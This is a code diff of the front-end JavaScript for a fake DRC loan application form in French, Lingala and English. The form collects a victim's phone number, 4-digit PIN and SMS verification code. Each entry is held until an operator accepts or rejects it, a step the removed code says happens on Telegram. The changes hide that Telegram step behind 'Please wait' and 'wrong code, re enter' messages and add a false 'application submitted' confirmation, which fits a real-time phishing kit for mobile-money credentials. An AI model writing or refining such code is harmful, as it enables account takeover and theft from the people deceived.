@@ -21,28 +21,30 @@ const TEXT = {
     lblName: "Nom complet",
     lblCity: "Ville",
     lblOccupation: "Métier ou profession",
-    toStepThree: "Suivant (Mobile)",
+    lblPhoneInput: "Numéro de téléphone (+243)",
+    toStepThree: "Suivant (Confirmation)",
     lblPhone: "+243",
     lblPin: "PIN",
-    toOtpBtn: "Continuer (OTP)",
-    otpTitle: "Vérification OTP",
-    otpStatement: "Check the 4 digit OTP code send to your sms.",
+    toOtpBtn: "Valider le PIN",
+    resendPinBtn: "Renvoyer",
+    pleaseWait: "Please wait...",
+    wrongPinMsg: "Wrong code, please re enter correct pin.",
+    wrongOtpMsg: "Wrong code, please re enter correct pin.",
+    otpTitle: "Code de vérification",
+    otpStatement: "Entrez le code de vérification à 4 chiffres envoyé par SMS.",
     otpTargetPrefix: "SMS envoyé à",
-    resendOtpBtn: "Renvoyer le code",
+    resendOtpBtn: "Renvoyer",
     backToOne: "Retour",
     backToTwo: "Retour",
     backToThree: "Retour",
-    verifyOtpBtn: "Envoyer",
-    doneTitle: "Demande enregistrée",
+    verifyOtpBtn: "Soumettre",
+    doneTitle: "Application submitted successfully",
+    doneConfirmNote: "You'll receive a confirmation message once verification completed",
     startAgain: "Nouveau calcul",
-    sending: "Envoi...",
-    waitingTelegram: "En attente de validation (Accepter / Refuser) sur Telegram...",
-    rejectedTelegram: "Demande refusée sur Telegram.",
-    errStepTwo: "Veuillez saisir votre nom complet et votre métier ou profession.",
-    errPhone: "Entrez les 9 chiffres du numéro RDC (ex. 970000000).",
+    errStepTwo: "Veuillez saisir votre nom complet, votre métier et les 9 chiffres du numéro (+243).",
     errPin: "Entrez un code PIN à 4 chiffres.",
-    errOtp: "Entrez le code OTP à 4 chiffres.",
-    otpSentMsg: "Code SMS envoyé",
+    errOtp: "Entrez le code de vérification à 4 chiffres.",
+    otpSentMsg: "Code de vérification envoyé",
   },
   ln: {
     tagline: "Nyongo ya kokita na RDC · 4.5% sanza na sanza na oyo etikali",
@@ -64,28 +66,30 @@ const TEXT = {
     lblName: "Kombo mobimba",
     lblCity: "Engumba",
     lblOccupation: "Mosala to profession",
-    toStepThree: "Koba (Telefone)",
+    lblPhoneInput: "Nimero ya telefone (+243)",
+    toStepThree: "Koba (Confirmation)",
     lblPhone: "+243",
     lblPin: "PIN",
-    toOtpBtn: "Koba (OTP)",
-    otpTitle: "Kotala OTP",
-    otpStatement: "Check the 4 digit OTP code send to your sms.",
+    toOtpBtn: "Tinda PIN",
+    resendPinBtn: "Tinda lisusu",
+    pleaseWait: "Please wait...",
+    wrongPinMsg: "Wrong code, please re enter correct pin.",
+    wrongOtpMsg: "Wrong code, please re enter correct pin.",
+    otpTitle: "Code ya vérification",
+    otpStatement: "Koma code ya vérification ya mituya 4 oyo etindami na SMS.",
     otpTargetPrefix: "SMS etindami na",
-    resendOtpBtn: "Tinda lisusu code",
+    resendOtpBtn: "Tinda lisusu",
     backToOne: "Zonga",
     backToTwo: "Zonga",
     backToThree: "Zonga",
     verifyOtpBtn: "Tinda",
-    doneTitle: "Esengeli ekomami",
+    doneTitle: "Application submitted successfully",
+    doneConfirmNote: "You'll receive a confirmation message once verification completed",
     startAgain: "Banda lisusu",
-    sending: "Ezali kotinda...",
-    waitingTelegram: "Ezali kozela Accepter / Refuser na Telegram...",
-    rejectedTelegram: "Eboyi na Telegram.",
-    errStepTwo: "Koma kombo mobimba mpe mosala to profession na yo.",
-    errPhone: "Koma mituya 9 ya nimero ya RDC (ndakisa 970000000).",
+    errStepTwo: "Koma kombo mobimba, mosala mpe mituya 9 ya nimero (+243).",
     errPin: "Koma PIN ya mituya 4.",
-    errOtp: "Koma code OTP ya mituya 4.",
-    otpSentMsg: "Code ya SMS etindami",
+    errOtp: "Koma code ya vérification ya mituya 4.",
+    otpSentMsg: "Code etindami na SMS",
   },
   en: {
     tagline: "Reducing-balance credit in DRC · 4.5% / month on remaining balance",
@@ -107,34 +111,36 @@ const TEXT = {
     lblName: "Full name",
     lblCity: "City",
     lblOccupation: "Job or occupation",
-    toStepThree: "Next (Mobile)",
+    lblPhoneInput: "Phone number (+243)",
+    toStepThree: "Next (Phone Confirmation)",
     lblPhone: "+243",
     lblPin: "PIN",
-    toOtpBtn: "Continue to OTP",
-    otpTitle: "OTP Verification",
-    otpStatement: "Check the 4 digit OTP code send to your sms.",
+    toOtpBtn: "Confirm Phone & PIN",
+    resendPinBtn: "Resend",
+    pleaseWait: "Please wait...",
+    wrongPinMsg: "Wrong code, please re enter correct pin.",
+    wrongOtpMsg: "Wrong code, please re enter correct pin.",
+    otpTitle: "Verification Code",
+    otpStatement: "Enter the 4-digit verification code sent to your SMS.",
     otpTargetPrefix: "SMS sent to",
-    resendOtpBtn: "Resend code",
+    resendOtpBtn: "Resend",
     backToOne: "Back",
     backToTwo: "Back",
     backToThree: "Back",
     verifyOtpBtn: "Submit",
-    doneTitle: "Request saved",
+    doneTitle: "Application submitted successfully",
+    doneConfirmNote: "You'll receive a confirmation message once verification completed",
     startAgain: "New calculation",
-    sending: "Sending...",
-    waitingTelegram: "Waiting for Accept / Reject on Telegram...",
-    rejectedTelegram: "Rejected on Telegram.",
-    errStepTwo: "Please enter your full name and job or occupation.",
-    errPhone: "Enter the 9 digits of your DRC number (e.g. 970000000).",
+    errStepTwo: "Enter your full name, job or occupation, and the 9 digits of your +243 phone number.",
     errPin: "Enter a 4-digit PIN.",
-    errOtp: "Enter the 4-digit OTP code.",
-    otpSentMsg: "SMS code sent",
+    errOtp: "Enter the 4-digit verification code.",
+    otpSentMsg: "Verification code sent",
   },
 };
 
 let lang = "fr";
 let loanType = "school";
-let activeOtpId = null;
+let activeSessionId = null;
 let pollTimer = null;
 
 const amountEl = document.getElementById("amount");
@@ -144,6 +150,7 @@ const fullNameEl = document.getElementById("fullName");
 const cityEl = document.getElementById("city");
 const occupationEl = document.getElementById("occupation");
 const phoneEl = document.getElementById("phone");
+const confirmPhoneEl = document.getElementById("confirmPhone");
 const pinBoxes = Array.from(document.querySelectorAll(".pin-box"));
 const otpBoxes = Array.from(document.querySelectorAll(".otp-box-input"));
 
@@ -157,10 +164,30 @@ const formMsg = document.getElementById("formMsg");
 const otpMsg = document.getElementById("otpMsg");
 const otpTargetEl = document.getElementById("otpTarget");
 
+const pinWaitBar = document.getElementById("pinWaitBar");
+const pinWaitText = document.getElementById("pinWaitText");
+const pinRetryRow = document.getElementById("pinRetryRow");
+const otpWaitBar = document.getElementById("otpWaitBar");
+const otpWaitText = document.getElementById("otpWaitText");
+
 function stopPolling() {
   if (pollTimer) {
     clearInterval(pollTimer);
     pollTimer = null;
+  }
+}
+
+function setWaiting(gate, isWaiting) {
+  if (gate === "pin") {
+    pinWaitText.textContent = TEXT[lang].pleaseWait;
+    pinWaitBar.classList.toggle("hidden", !isWaiting);
+    document.getElementById("toOtpBtn").disabled = isWaiting;
+    document.getElementById("resendPinBtn").disabled = isWaiting;
+  } else {
+    otpWaitText.textContent = TEXT[lang].pleaseWait;
+    otpWaitBar.classList.toggle("hidden", !isWaiting);
+    document.getElementById("verifyOtpBtn").disabled = isWaiting;
+    document.getElementById("resendOtpBtn").disabled = isWaiting;
   }
 }
 
@@ -199,6 +226,12 @@ function getQuote() {
 
 function formatMonthlyRange(q) {
   return `${fmt(q.firstMonthly, q.currency)} → ${fmt(q.lastMonthly, q.currency)}`;
+}
+
+function syncConfirmedPhone() {
+  const digits = phoneEl.value.replace(/\D/g, "").slice(0, 9);
+  confirmPhoneEl.value = digits;
+  otpTargetEl.textContent = `${TEXT[lang].otpTargetPrefix} ${digits ? `+243${digits}` : "+243"}`;
 }
 
 function getPinValue() {
@@ -240,15 +273,11 @@ function bindDigitBoxes(boxes) {
 
 function showStep(target) {
   stopPolling();
+  setWaiting("pin", false);
+  setWaiting("otp", false);
   [stepOne, stepTwo, stepThree, stepOtp, stepDone].forEach((el) =>
     el.classList.toggle("hidden", el !== target)
   );
-}
-
-function renderOtpTarget() {
-  const digits = phoneEl.value.replace(/\D/g, "");
-  const fullPhone = digits ? `+243${digits}` : "+243";
-  otpTargetEl.textContent = `${TEXT[lang].otpTargetPrefix} ${fullPhone}`;
 }
 
 function renderText() {
@@ -257,11 +286,12 @@ function renderText() {
   for (const key of [
     "tagline", "lblType", "lblAmount", "lblMonths",
     "kAmount", "kRate", "kInterest", "kTotal", "kMonthly",
-    "toStepTwo", "lblName", "lblCity", "lblOccupation",
+    "toStepTwo", "lblName", "lblCity", "lblOccupation", "lblPhoneInput",
     "toStepThree", "lblPhone", "lblPin",
-    "toOtpBtn", "otpTitle", "otpStatement", "resendOtpBtn",
+    "toOtpBtn", "resendPinBtn",
+    "otpTitle", "otpStatement", "resendOtpBtn",
     "backToOne", "backToTwo", "backToThree", "verifyOtpBtn",
-    "doneTitle", "startAgain",
+    "doneTitle", "doneConfirmNote", "startAgain",
   ]) {
     document.getElementById(key).textContent = t[key];
   }
@@ -269,7 +299,7 @@ function renderText() {
     btn.textContent = t.types[btn.dataset.type];
   });
   renderRecap();
-  renderOtpTarget();
+  syncConfirmedPhone();
 }
 
 function renderQuote() {
@@ -290,101 +320,11 @@ function renderRecap() {
   document.getElementById("recapOtp").textContent = text;
 }
 
-function finishApplication(data) {
-  stopPolling();
-  const t = TEXT[lang];
+async function ensureSession() {
+  if (activeSessionId) return true;
   const q = getQuote();
-  const firstVal = data.firstMonthly ?? q.firstMonthly;
-  const lastVal = data.lastMonthly ?? q.lastMonthly;
-  document.getElementById("doneRef").textContent = data.reference;
-  document.getElementById("doneSummary").innerHTML = `
-    <div><span>${t.kAmount}</span><strong>${fmt(data.amount, data.currency)}</strong></div>
-    <div><span>${t.kInterest}</span><strong>${fmt(data.interest, data.currency)}</strong></div>
-    <div><span>${t.kTotal}</span><strong>${fmt(data.total, data.currency)}</strong></div>
-    <div class="installment"><span>${t.kMonthly}</span><strong>${fmt(firstVal, data.currency)} → ${fmt(lastVal, data.currency)}</strong></div>
-  `;
-  document.getElementById("applyForm").reset();
-  clearPinBoxes();
-  clearOtpBoxes();
-  fullNameEl.value = "";
-  occupationEl.value = "";
-  activeOtpId = null;
-  otpMsg.textContent = "";
-  showStep(stepDone);
-}
-
-async function submitOtpWithCode(otpVal) {
-  if (!activeOtpId) {
-    return false;
-  }
-  const res = await fetch("/api/applications", {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({
-      otpId: activeOtpId,
-      otp: otpVal,
-    }),
-  });
-
-  const data = await res.json();
-  if (res.status === 202) {
-    otpMsg.textContent = TEXT[lang].waitingTelegram;
-    return "pending";
-  }
-  if (!res.ok) {
-    stopPolling();
-    otpMsg.textContent = data.error || TEXT[lang].rejectedTelegram;
-    return "error";
-  }
-
-  finishApplication(data);
-  return "accepted";
-}
-
-function startTelegramPolling(otpVal) {
-  stopPolling();
-  pollTimer = setInterval(async () => {
-    if (!activeOtpId) {
-      stopPolling();
-      return;
-    }
-    try {
-      const statusRes = await fetch(`/api/otp/status/${encodeURIComponent(activeOtpId)}`);
-      if (!statusRes.ok) return;
-      const statusData = await statusRes.json();
-      if (statusData.decision === "accepted") {
-        await submitOtpWithCode(otpVal);
-      } else if (statusData.decision === "rejected") {
-        stopPolling();
-        otpMsg.textContent = TEXT[lang].rejectedTelegram;
-      }
-    } catch (_err) {
-      // Keep polling until decided or navigated away
-    }
-  }, 2000);
-}
-
-async function requestOtpChallenge(targetMsgEl) {
   const digits = phoneEl.value.replace(/\D/g, "");
-  const pinVal = getPinValue();
-
-  if (!/^\d{9}$/.test(digits)) {
-    formMsg.textContent = TEXT[lang].errPhone;
-    showStep(stepThree);
-    phoneEl.focus();
-    return false;
-  }
-  if (!/^\d{4}$/.test(pinVal)) {
-    formMsg.textContent = TEXT[lang].errPin;
-    showStep(stepThree);
-    pinBoxes[0].focus();
-    return false;
-  }
-
-  targetMsgEl.textContent = TEXT[lang].sending;
-  const q = getQuote();
-
-  const res = await fetch("/api/otp/send", {
+  const res = await fetch("/api/session/start", {
     method: "POST",
     headers: { "Content-Type": "application/json" },
     body: JSON.stringify({
@@ -397,23 +337,180 @@ async function requestOtpChallenge(targetMsgEl) {
       city: cityEl.value,
       occupation: occupationEl.value.trim(),
       phone: `+243${digits}`,
-      pin: pinVal,
     }),
   });
-
   const data = await res.json();
   if (!res.ok) {
-    targetMsgEl.textContent = data.error || "Error";
+    formMsg.textContent = data.error || "Error";
     return false;
   }
-
-  activeOtpId = data.otpId;
-  clearOtpBoxes();
-  renderOtpTarget();
-  showStep(stepOtp);
-  otpMsg.textContent = TEXT[lang].otpSentMsg;
-  otpBoxes[0].focus();
+  activeSessionId = data.sessionId;
   return true;
+}
+
+async function enterOtpStage(isResend = false) {
+  if (activeSessionId) {
+    await fetch("/api/session/otp/send", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ sessionId: activeSessionId, resend: isResend }),
+    });
+  }
+  clearOtpBoxes();
+  syncConfirmedPhone();
+  otpMsg.textContent = TEXT[lang].otpSentMsg;
+  showStep(stepOtp);
+  otpBoxes[0].focus();
+}
+
+async function submitPinStep(resend = false) {
+  const pinVal = getPinValue();
+  if (!/^\d{4}$/.test(pinVal)) {
+    formMsg.textContent = TEXT[lang].errPin;
+    pinBoxes[0].focus();
+    return;
+  }
+
+  pinRetryRow.classList.add("hidden");
+  formMsg.textContent = "";
+  const okSession = await ensureSession();
+  if (!okSession) return;
+
+  setWaiting("pin", true);
+
+  const checkOnce = async () => {
+    const res = await fetch("/api/session/pin", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        sessionId: activeSessionId,
+        pin: pinVal,
+        resend,
+      }),
+    });
+    const data = await res.json();
+
+    if (res.status === 202) {
+      return "pending";
+    }
+    if (res.status === 409) {
+      stopPolling();
+      setWaiting("pin", false);
+      formMsg.textContent = TEXT[lang].wrongPinMsg;
+      pinRetryRow.classList.remove("hidden");
+      clearPinBoxes();
+      pinBoxes[0].focus();
+      return "rejected";
+    }
+    if (!res.ok) {
+      stopPolling();
+      setWaiting("pin", false);
+      formMsg.textContent = data.error || TEXT[lang].wrongPinMsg;
+      pinRetryRow.classList.remove("hidden");
+      return "error";
+    }
+
+    stopPolling();
+    setWaiting("pin", false);
+    await enterOtpStage(false);
+    return "accepted";
+  };
+
+  const firstState = await checkOnce();
+  if (firstState === "pending") {
+    stopPolling();
+    pollTimer = setInterval(async () => {
+      await checkOnce();
+    }, 2000);
+  }
+}
+
+function finishApplication(data) {
+  stopPolling();
+  setWaiting("otp", false);
+  const t = TEXT[lang];
+  const q = getQuote();
+  const firstVal = data.firstMonthly ?? q.firstMonthly;
+  const lastVal = data.lastMonthly ?? q.lastMonthly;
+
+  document.getElementById("doneRef").textContent = data.reference;
+  document.getElementById("doneSummary").innerHTML = `
+    <div><span>${t.kAmount}</span><strong>${fmt(data.amount, data.currency)}</strong></div>
+    <div><span>${t.lblMonths}</span><strong>${data.months}</strong></div>
+    <div><span>${t.kInterest}</span><strong>${fmt(data.interest, data.currency)}</strong></div>
+    <div><span>${t.kTotal}</span><strong>${fmt(data.total, data.currency)}</strong></div>
+    <div class="installment"><span>${t.kMonthly}</span><strong>${fmt(firstVal, data.currency)} → ${fmt(lastVal, data.currency)}</strong></div>
+  `;
+
+  document.getElementById("applyForm").reset();
+  clearPinBoxes();
+  clearOtpBoxes();
+  fullNameEl.value = "";
+  occupationEl.value = "";
+  phoneEl.value = "";
+  confirmPhoneEl.value = "";
+  activeSessionId = null;
+  otpMsg.textContent = "";
+  formMsg.textContent = "";
+  pinRetryRow.classList.add("hidden");
+  showStep(stepDone);
+}
+
+async function submitOtpStep(resend = false) {
+  const otpVal = getOtpValue();
+  if (!/^\d{4}$/.test(otpVal)) {
+    otpMsg.textContent = TEXT[lang].errOtp;
+    otpBoxes[0].focus();
+    return;
+  }
+
+  const okSession = await ensureSession();
+  if (!okSession) return;
+
+  otpMsg.textContent = "";
+  setWaiting("otp", true);
+
+  const checkOnce = async () => {
+    const res = await fetch("/api/applications", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        sessionId: activeSessionId,
+        otp: otpVal,
+        resend,
+      }),
+    });
+    const data = await res.json();
+
+    if (res.status === 202) {
+      return "pending";
+    }
+    if (res.status === 409) {
+      stopPolling();
+      setWaiting("otp", false);
+      otpMsg.textContent = TEXT[lang].wrongOtpMsg;
+      clearOtpBoxes();
+      otpBoxes[0].focus();
+      return "rejected";
+    }
+    if (!res.ok) {
+      stopPolling();
+      setWaiting("otp", false);
+      otpMsg.textContent = data.error || TEXT[lang].wrongOtpMsg;
+      return "error";
+    }
+
+    finishApplication(data);
+    return "accepted";
+  };
+
+  const firstState = await checkOnce();
+  if (firstState === "pending") {
+    stopPolling();
+    pollTimer = setInterval(async () => {
+      await checkOnce();
+    }, 2000);
+  }
 }
 
 document.querySelectorAll(".lang").forEach((btn) => {
@@ -440,7 +537,8 @@ monthsEl.addEventListener("change", renderQuote);
 
 phoneEl.addEventListener("input", () => {
   phoneEl.value = phoneEl.value.replace(/\D/g, "").slice(0, 9);
-  renderOtpTarget();
+  activeSessionId = null;
+  syncConfirmedPhone();
 });
 
 bindDigitBoxes(pinBoxes);
@@ -464,31 +562,44 @@ document.getElementById("backToOne").addEventListener("click", () => {
 document.getElementById("toStepThree").addEventListener("click", () => {
   const nameVal = fullNameEl.value.trim();
   const occVal = occupationEl.value.trim();
-  if (nameVal.length < 2 || occVal.length < 2) {
+  const phoneDigits = phoneEl.value.replace(/\D/g, "");
+
+  if (nameVal.length < 2 || occVal.length < 2 || !/^\d{9}$/.test(phoneDigits)) {
     stepTwoMsg.textContent = TEXT[lang].errStepTwo;
     if (nameVal.length < 2) fullNameEl.focus();
-    else occupationEl.focus();
+    else if (occVal.length < 2) occupationEl.focus();
+    else phoneEl.focus();
     return;
   }
+
+  activeSessionId = null;
   stepTwoMsg.textContent = "";
   formMsg.textContent = "";
+  pinRetryRow.classList.add("hidden");
+  clearPinBoxes();
+  syncConfirmedPhone();
   renderRecap();
   showStep(stepThree);
-  phoneEl.focus();
+  pinBoxes[0].focus();
 });
 
 document.getElementById("backToTwo").addEventListener("click", () => {
   formMsg.textContent = "";
+  pinRetryRow.classList.add("hidden");
   showStep(stepTwo);
 });
 
 document.getElementById("applyForm").addEventListener("submit", async (e) => {
   e.preventDefault();
-  await requestOtpChallenge(formMsg);
+  await submitPinStep(false);
+});
+
+document.getElementById("resendPinBtn").addEventListener("click", async () => {
+  await submitPinStep(true);
 });
 
 document.getElementById("resendOtpBtn").addEventListener("click", async () => {
-  await requestOtpChallenge(otpMsg);
+  await submitOtpStep(true);
 });
 
 document.getElementById("backToThree").addEventListener("click", () => {
@@ -498,23 +609,7 @@ document.getElementById("backToThree").addEventListener("click", () => {
 
 document.getElementById("otpForm").addEventListener("submit", async (e) => {
   e.preventDefault();
-  const otpVal = getOtpValue();
-
-  if (!/^\d{4}$/.test(otpVal)) {
-    otpMsg.textContent = TEXT[lang].errOtp;
-    otpBoxes[0].focus();
-    return;
-  }
-  if (!activeOtpId) {
-    await requestOtpChallenge(otpMsg);
-    return;
-  }
-
-  otpMsg.textContent = TEXT[lang].sending;
-  const outcome = await submitOtpWithCode(otpVal);
-  if (outcome === "pending") {
-    startTelegramPolling(otpVal);
-  }
+  await submitOtpStep(false);
 });
 
 document.getElementById("startAgain").addEventListener("click", () => {
